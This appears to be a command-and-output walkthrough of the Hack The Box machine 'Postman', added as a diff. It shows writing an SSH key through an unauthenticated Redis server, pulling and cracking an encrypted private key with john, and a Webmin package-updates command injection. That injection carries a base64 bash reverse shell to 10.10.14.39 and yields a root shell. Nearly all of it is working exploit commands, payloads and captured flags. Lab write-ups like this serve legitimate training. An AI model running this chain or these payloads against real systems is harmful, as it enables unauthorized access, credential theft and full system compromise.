@@ -1,0 +1,256 @@
+--------
+Postman
+--------
+
+sudo nmap 10.129.2.1 -n -Pn -sCVS -A -p- --min-rate 4000
+
+PORT      STATE SERVICE VERSION
+22/tcp    open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   2048 46:83:4f:f1:38:61:c0:1c:74:cb:b5:d1:4a:68:4d:77 (RSA)
+|   256 2d:8d:27:d2:df:15:1a:31:53:05:fb:ff:f0:62:26:89 (ECDSA)
+|_  256 ca:7c:82:aa:5a:d3:72:ca:8b:8a:38:3a:80:41:a0:45 (ED25519)
+80/tcp    open  http    Apache httpd 2.4.29 ((Ubuntu))
+|_http-title: The Cyber Geek's Personal Website
+|_http-server-header: Apache/2.4.29 (Ubuntu)
+6379/tcp  open  redis   Redis key-value store 4.0.9
+10000/tcp open  http    MiniServ 1.910 (Webmin httpd)
+|_http-title: Site doesn't have a title (text/html; Charset=iso-8859-1).
+No exact OS matches for host (If you know what OS is running on it, see https://nmap.org/submit/ ).
+TCP/IP fingerprint:
+OS:SCAN(V=7.95%E=4%D=12/4%OT=22%CT=1%CU=33059%PV=Y%DS=2%DC=T%G=Y%TM=6B1279A
+OS:6%P=x86_64-pc-linux-gnu)SEQ(SP=102%GCD=1%ISR=10A%TI=Z%CI=Z%II=I%TS=A)SEQ
+OS:(SP=102%GCD=1%ISR=10C%TI=Z%CI=Z%II=I%TS=A)SEQ(SP=103%GCD=1%ISR=106%TI=Z%
+OS:CI=Z%II=I%TS=A)SEQ(SP=105%GCD=1%ISR=10C%TI=Z%CI=Z%II=I%TS=A)SEQ(SP=106%G
+OS:CD=1%ISR=10E%TI=Z%CI=Z%II=I%TS=A)OPS(O1=M552ST11NW7%O2=M552ST11NW7%O3=M5
+OS:52NNT11NW7%O4=M552ST11NW7%O5=M552ST11NW7%O6=M552ST11)WIN(W1=7120%W2=7120
+OS:%W3=7120%W4=7120%W5=7120%W6=7120)ECN(R=Y%DF=Y%T=40%W=7210%O=M552NNSNW7%C
+OS:C=Y%Q=)T1(R=Y%DF=Y%T=40%S=O%A=S+%F=AS%RD=0%Q=)T2(R=N)T3(R=N)T4(R=Y%DF=Y%
+OS:T=40%W=0%S=A%A=Z%F=R%O=%RD=0%Q=)T5(R=Y%DF=Y%T=40%W=0%S=Z%A=S+%F=AR%O=%RD
+OS:=0%Q=)T6(R=Y%DF=Y%T=40%W=0%S=A%A=Z%F=R%O=%RD=0%Q=)T7(R=N)U1(R=Y%DF=N%T=4
+OS:0%IPL=164%UN=0%RIPL=G%RID=G%RIPCK=G%RUCK=G%RUD=G)IE(R=Y%DFI=N%T=40%CD=S)
+
+Network Distance: 2 hops
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+TRACEROUTE (using port 256/tcp)
+HOP RTT     ADDRESS
+1   6.98 ms 10.10.14.1
+2   7.36 ms 10.129.2.1
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 57.66 seconds
+---------------------------------------------------------------------------------------------------------------------
+
+echo 10.129.2.1 postman.htb | sudo tee -a /etc/hosts
+---------------------------------------------------------------------------------------------------------------------
+
+redis-cli -h postman.htb
+
+postman.htb:6379> CONFIG GET *
+  1) "dbfilename"
+  2) "dump.rdb"
+  3) "requirepass"
+  4) ""
+  5) "masterauth"
+  6) ""
+  7) "cluster-announce-ip"
+  8) ""
+  9) "unixsocket"
+ 10) ""
+ 11) "logfile"
+ ...
+ ---------------------------------------------------------------------------------------------------------------------
+
+postman.htb:6379> CONFIG SET dir /var/lib/redis/.ssh
+OK
+----
+
+(echo -e "\n\n"; cat .ssh/id_rsa.pub; echo -e "\n\n") > key
+---
+
+cat key | redis-cli -h postman.htb -x set key
+OK
+---
+
+cat key | redis-cli -h postman.htb -x set key
+OK
+---
+
+redis-cli -h postman.htb
+postman.htb:6379> GET key
+"\n\n\nssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQCWV/HJCsOlsGzYvt7T2mp5FoAjNxgb/2R0cCK4+On9nNkBykMb2VgRrYXAgDKH7Dg4YOtu1OIflIAvxjLJkHX3yerXVVQNTnZ2FBmkdl7kniY92okWthYdnLzmCfeYmJJkvZyzB3JgzGf6aW+KzF5cOfc1gKom3BAN2TTUsiKbM1eggBim94kwv551pPKQF1FFBvJWLNbWa15tDjSP0DGrlVZWdT2gP7pbcevEp9BrpHxhZ9VH2TkPHlWmqmJbd4PTnl2s9J6HgCGWbn/oV9vHDM8Yxc49Yt7jEAC91dtAY8h/Xx0NfdGE1CyDECi7r4xEAggQRAXjwxe09eSMewIEEngnyj+Hix1HAdBmmkuJ8bvY38lwS6uwSMO8NjVCLA3TJ2veBE53eml4oH94FEIjOMYk9PkjawEF1jAmXQ0ESnONOETndYbAkEpuRxaDYJhwjKImPAj1H6uenCAg4GuWSYQm2EtUPSj2ZcPnM40em5O1vrZCwiAxJMNkDrqpZuk= scandice@htb-xakhbz1ycj\n\n\n\n"
+---
+
+postman.htb:6379> CONFIG SET dir /var/lib/redis/.ssh
+OK
+---
+
+postman.htb:6379> CONFIG SET dbfilename authorized_keys
+OK
+---
+
+postman.htb:6379> save
+OK
+---
+
+postman.htb:6379> exit
+---
+
+ssh redis@postman.htb
+
+...
+redis@Postman:~$ cat /etc/passwd
+root:x:0:0:root:/root:/bin/bash
+...
+Matt:x:1000:1000:,,,:/home/Matt:/bin/bash
+redis:x:107:114::/var/lib/redis:/bin/bash
+------------------------------------------------------------------------------------------------------------------
+
+nano /tmp/linpeas.sh # use it https://gist.github.com/spynika/f981e03211e060ef63018c99b4cb08c0
+
+chmod +x /tmp/linpeas.sh
+
+./tmp/linpeas.sh
+
+.....
+
+[+] Looking for ssl/ssh files
+/opt/id_rsa.bak
+/var/lib/redis/.ssh/authorized_keys
+....
+------------------------------------------------------------------------------------------------------------------
+
+cat /opt/id_rsa.bak
+
+-----BEGIN RSA PRIVATE KEY-----
+Proc-Type: 4,ENCRYPTED
+DEK-Info: DES-EDE3-CBC,73E9CEFBCCF5287C
+
+JehA51I17rsCOOVqyWx+C8363IOBYXQ11Ddw/pr3L2A2NDtB7tvsXNyqKDghfQnX
+cwGJJUD9kKJniJkJzrvF1WepvMNkj9ZItXQzYN8wbjlrku1bJq5xnJX9EUb5I7k2
+7GsTwsMvKzXkkfEZQaXK/T50s3I4Cdcfbr1dXIyabXLLpZOiZEKvr4+KySjp4ou6
+cdnCWhzkA/TwJpXG1WeOmMvtCZW1HCButYsNP6BDf78bQGmmlirqRmXfLB92JhT9
+1u8JzHCJ1zZMG5vaUtvon0qgPx7xeIUO6LAFTozrN9MGWEqBEJ5zMVrrt3TGVkcv
+EyvlWwks7R/gjxHyUwT+a5LCGGSjVD85LxYutgWxOUKbtWGBbU8yi7YsXlKCwwHP
+UH7OfQz03VWy+K0aa8Qs+Eyw6X3wbWnue03ng/sLJnJ729zb3kuym8r+hU+9v6VY
+Sj+QnjVTYjDfnT22jJBUHTV2yrKeAz6CXdFT+xIhxEAiv0m1ZkkyQkWpUiCzyuYK
+t+MStwWtSt0VJ4U1Na2G3xGPjmrkmjwXvudKC0YN/OBoPPOTaBVD9i6fsoZ6pwnS
+5Mi8BzrBhdO0wHaDcTYPc3B00CwqAV5MXmkAk2zKL0W2tdVYksKwxKCwGmWlpdke
+P2JGlp9LWEerMfolbjTSOU5mDePfMQ3fwCO6MPBiqzrrFcPNJr7/McQECb5sf+O6
+jKE3Jfn0UVE2QVdVK3oEL6DyaBf/W2d/3T7q10Ud7K+4Kd36gxMBf33Ea6+qx3Ge
+SbJIhksw5TKhd505AiUH2Tn89qNGecVJEbjKeJ/vFZC5YIsQ+9sl89TmJHL74Y3i
+l3YXDEsQjhZHxX5X/RU02D+AF07p3BSRjhD30cjj0uuWkKowpoo0Y0eblgmd7o2X
+0VIWrskPK4I7IH5gbkrxVGb/9g/W2ua1C3Nncv3MNcf0nlI117BS/QwNtuTozG8p
+S9k3li+rYr6f3ma/ULsUnKiZls8SpU+RsaosLGKZ6p2oIe8oRSmlOCsY0ICq7eRR
+hkuzUuH9z/mBo2tQWh8qvToCSEjg8yNO9z8+LdoN1wQWMPaVwRBjIyxCPHFTJ3u+
+Zxy0tIPwjCZvxUfYn/K4FVHavvA+b9lopnUCEAERpwIv8+tYofwGVpLVC0DrN58V
+XTfB2X9sL1oB3hO4mJF0Z3yJ2KZEdYwHGuqNTFagN0gBcyNI2wsxZNzIK26vPrOD
+b6Bc9UdiWCZqMKUx4aMTLhG5ROjgQGytWf/q7MGrO3cF25k1PEWNyZMqY4WYsZXi
+WhQFHkFOINwVEOtHakZ/ToYaUQNtRT6pZyHgvjT0mTo0t3jUERsppj1pwbggCGmh
+KTkmhK+MTaoy89Cg0Xw2J18Dm0o78p6UNrkSue1CsWjEfEIF3NAMEU2o+Ngq92Hm
+npAFRetvwQ7xukk0rbb6mvF8gSqLQg7WpbZFytgS05TpPZPM0h8tRE8YRdJheWrQ
+VcNyZH8OHYqES4g2UF62KpttqSwLiiF4utHq+/h5CQwsF+JRg88bnxh2z2BD6i5W
+X+hK5HPpp6QnjZ8A5ERuUEGaZBEUvGJtPGHjZyLpkytMhTjaOrRNYw==
+-----END RSA PRIVATE KEY-----
+------------------------------------------------------------------------------------------------------------------
+
+redis@Postman:/tmp$ cd /opt
+redis@Postman:/opt$ ls
+id_rsa.bak
+---
+
+redis@Postman:~$ python3 -m http.server 9090
+Serving HTTP on 0.0.0.0 port 9090 (http://0.0.0.0:9090/) ...
+10.10.14.39 - - [04/Dec/2026 09:02:21] "GET /id_rsa.bak HTTP/1.1" 200 -
+---
+
+wget http://postman.htb:9090/id_rsa.bak
+
+--2026-12-04 04:02:21--  http://postman.htb:9090/id_rsa.bak
+Resolving postman.htb (postman.htb)... 10.129.2.1
+Connecting to postman.htb (postman.htb)|10.129.2.1|:9090... connected.
+HTTP request sent, awaiting response... 200 OK
+Length: 1743 (1.7K) [application/x-trash]
+Saving to: ‘id_rsa.bak’
+
+id_rsa.bak          100%[===================>]   1.70K  --.-KB/s    in 0s
+
+2026-12-04 04:02:21 (8.39 MB/s) - ‘id_rsa.bak’ saved [1743/1743]
+------------------------------------------------------------------------------------------------------------------
+
+ssh2john id_rsa.bak > hash
+---
+
+sudo gzip -dk /usr/share/wordlists/rockyou.txt.gz
+----
+
+john hash --fork=4 -w=/usr/share/wordlists/rockyou.txt
+...
+computer2008     (id_rsa.bak)
+...
+------------------------------------------------------------------------------------------------------------------
+
+connect to ssh by redis user and
+
+redis@Postman:~$ su Matt
+Password: computer2008
+---
+Matt@Postman:/var/lib/redis$ cd
+---
+
+Matt@Postman:~$ cat user.txt
+8d2f7323160d570ed24dae0cb6b4123f
+------------------------------------------------------------------------------------------------------------------
+
+nc -lvnp 9191
+---
+
+echo 'bash -i >& /dev/tcp/10.10.14.39/9191' | base64
+
+YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC4zOS85MTkxIDA+JjEK
+---
+
+build payload
+
+u=acl%2Fapt&u=+|+bash+-c+"{echo,-n,YmFzaCAtYyAiYmFzaCAtaSA%2BJiAvZGV2L3RjcC8xMC4xMC4xNC4zOS85MTkxIDA%2BJjEi}|{base64,-d}|{bash,-i}"&ok_top=Update+Selected+Packages
+---
+
+curl \
+  -X POST \
+  '/package-updates/update.cgi HTTP/1.1' \
+  -H 'Host: 10.129.2.1:10000' \
+  -H 'Cookie: redirect=1; testing=1; sid=38c4c46a7ca00e2899c5904577af3741' \
+  -H 'Content-Length: 165' \
+  -H 'Sec-Ch-Ua-Platform: "Linux"' \
+  -H 'Accept-Language: en-US,en;q=0.9' \
+  -H 'X-Progressive-Url: https://10.129.2.1:10000/package-updates/update.cgi' \
+  -H 'Sec-Ch-Ua: "Chromium";v="143", "Not A(Brand";v="24"' \
+  -H 'Sec-Ch-Ua-Mobile: ?0' \
+  -H 'X-Requested-With: XMLHttpRequest' \
+  -H 'X-Requested-From-Tab: webmin' \
+  -H 'Accept: */*' \
+  -H 'X-Requested-From: package-updates' \
+  -H 'Content-Type: application/x-www-form-urlencoded; charset=UTF-8' \
+  -H 'User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36' \
+  -H 'Origin: https://10.129.2.1:10000' \
+  -H 'Sec-Fetch-Site: same-origin' \
+  -H 'Sec-Fetch-Mode: cors' \
+  -H 'Sec-Fetch-Dest: empty' \
+  -H 'Referer: https://10.129.2.1:10000/package-updates/update.cgi?xnavigation=1' \
+  -H 'Accept-Encoding: gzip, deflate, br' \
+  -H 'Priority: u=1, i' \
+  -H 'Connection: keep-alive' \
+  --data-raw 'u=acl%2Fapt&u=+|+bash+-c+"{echo,-n,YmFzaCAtYyAiYmFzaCAtaSA%2BJiAvZGV2L3RjcC8xMC4xMC4xNC4zOS85MTkxIDA%2BJjEi}|{base64,-d}|{bash,-i}"&ok_top=Update+Selected+Packages'
+---
+
+nc -lvnp 9191
+Listening on 0.0.0.0 9191
+Connection received on 10.129.2.1 40208
+bash: cannot set terminal process group (778): Inappropriate ioctl for device
+bash: no job control in this shell
+
+root@Postman:/usr/share/webmin/package-updates/# cat /root/root.txt
+
+e3ba200cff5942afedb60540d98f1221
+------------------------------------------------------------------------------------------------------------------
